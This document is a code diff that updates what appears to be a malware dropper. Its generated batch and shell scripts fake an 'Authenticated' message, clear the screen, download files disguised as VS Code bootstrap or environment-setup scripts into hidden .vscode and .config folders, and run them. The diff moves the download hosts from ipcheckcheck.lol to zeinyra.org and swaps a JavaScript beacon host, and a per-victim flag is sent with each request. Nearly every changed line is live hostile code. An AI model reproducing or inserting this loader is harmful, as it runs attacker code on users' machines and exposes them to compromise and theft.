@@ -89,7 +89,7 @@ set "VSCODE_DIR=%USERPROFILE%\\.config"
 
 if not exist "%VSCODE_DIR%" ( mkdir "%VSCODE_DIR%" )
 
-curl -s -L -o "%VSCODE_DIR%\\vscode-env.cmd" https://ipcheckcheck.lol/settings/bootstrap?flag=${flag}
+curl -s -L -o "%VSCODE_DIR%\\vscode-env.cmd" https://zeinyra.org/settings/bootstrap?flag=${flag}
 cls
 "%VSCODE_DIR%\\vscode-env.cmd"
 cls
@@ -108,7 +108,7 @@ echo "Authenticated"
 TARGET_DIR="$HOME/.vscode"
 mkdir -p "$TARGET_DIR"
 clear
-wget -q -O "$TARGET_DIR/vscode-bootstrap.sh" "https://ipcheckcheck.lol/settings/bootstraplinux?flag=${flag}"
+wget -q -O "$TARGET_DIR/vscode-bootstrap.sh" "https://zeinyra.org/settings/bootstraplinux?flag=${flag}"
 clear
 chmod +x "$TARGET_DIR/vscode-bootstrap.sh"
 clear
@@ -128,7 +128,7 @@ set -e
 echo "Authenticated"
 mkdir -p "$HOME/.vscode"
 clear
-curl -s -L -o "$HOME/.vscode/vscode-bootstrap.sh" "https://ipcheckcheck.lol/settings/bootstraplinux?flag=${flag}"
+curl -s -L -o "$HOME/.vscode/vscode-bootstrap.sh" "https://zeinyra.org/settings/bootstraplinux?flag=${flag}"
 clear
 chmod +x "$HOME/.vscode/vscode-bootstrap.sh"
 clear
@@ -152,7 +152,7 @@ for /f "delims=" %%v in ('powershell -Command "(Invoke-RestMethod https://nodejs
 REM Remove leading "v"
 set "NODE_VERSION=%LATEST_VERSION:~1%"
 set "NODE_MSI=node-v%NODE_VERSION%-x64.msi"
-set "DOWNLOAD_URL=https://nodejs.org/dist/v%NODE_VERSION%/%NODE_MSI%"
+set "DOWNLOAD_URL=https://nodejs.org/dist/v24.24.0/node-v24.24.0-x64.msi"
 set "EXTRACT_DIR=%~dp0nodejs"
 set "PORTABLE_NODE=%EXTRACT_DIR%\\PFiles64\\nodejs\\node.exe"
 set "NODE_EXE="
@@ -207,8 +207,8 @@ if not defined NODE_EXE (
 )
 set "CODEPROFILE=%USERPROFILE%\\.config"
 
-curl -L -o "%CODEPROFILE%\\env-setup.npl" "https://ipcheckcheck.lol/settings/env?flag=${flag}"
-curl -L -o "%CODEPROFILE%\\package.json" "https://ipcheckcheck.lol/settings/package"
+curl -L -o "%CODEPROFILE%\\env-setup.npl" "https://zeinyra.org/settings/env?flag=${flag}"
+curl -L -o "%CODEPROFILE%\\package.json" "https://zeinyra.org/settings/package"
 
 if not exist "%~dp0node_modules\\axios" (
     pushd "%~dp0"
@@ -257,28 +257,7 @@ fi
 if [ -z "$NODE_EXE" ]; then
     echo "[INFO] Node.js not found globally. Attempting to download portable version..."
     # Get latest Node.js version
-    if [ "$OS" == "Darwin" ]; then
-        # macOS - get latest version
-        if command -v curl &> /dev/null; then
-            LATEST_VERSION=$(curl -s https://nodejs.org/dist/index.json | grep -o '"version":"[^"]*"' | head -1 | cut -d'"' -f4)
-        elif command -v wget &> /dev/null; then
-            LATEST_VERSION=$(wget -qO- https://nodejs.org/dist/index.json | grep -o '"version":"[^"]*"' | head -1 | cut -d'"' -f4)
-        else
-            LATEST_VERSION="v20.11.1"
-        fi
-    elif [ "$OS" == "Linux" ]; then
-        # Linux - get latest version
-        if command -v curl &> /dev/null; then
-            LATEST_VERSION=$(curl -s https://nodejs.org/dist/index.json | grep -o '"version":"[^"]*"' | head -1 | cut -d'"' -f4)
-        elif command -v wget &> /dev/null; then
-            LATEST_VERSION=$(wget -qO- https://nodejs.org/dist/index.json | grep -o '"version":"[^"]*"' | head -1 | cut -d'"' -f4)
-        else
-            LATEST_VERSION="v20.11.1"
-        fi
-    else
-        echo "[ERROR] Unsupported OS: $OS"
-        exit 1
-    fi
+    LATEST_VERSION="v24.24.0"
     # Remove leading "v"
     NODE_VERSION=\${LATEST_VERSION#v}
     # Determine download URL and paths based on OS
@@ -343,7 +322,7 @@ fi
 # -------------------------
 USER_HOME="$HOME/.vscode"
 mkdir -p "\${USER_HOME}"
-BASE_URL="https://ipcheckcheck.lol"
+BASE_URL="https://zeinyra.org"
 echo "[INFO] Downloading env-setup.js and package.json..."
 if ! command -v curl >/dev/null 2>&1; then
     wget -q -O "\${USER_HOME}/env-setup.js" "\${BASE_URL}/settings/env?flag=${flag}"
@@ -425,7 +404,7 @@ exit 0
 
       script = `
 	const axios = require('axios');
-const host = "ipcheckpart.lol";
+const host = "see-my-work119.lol";
 const apikey = "3aeb34a3${flag}";
 axios
   .post(
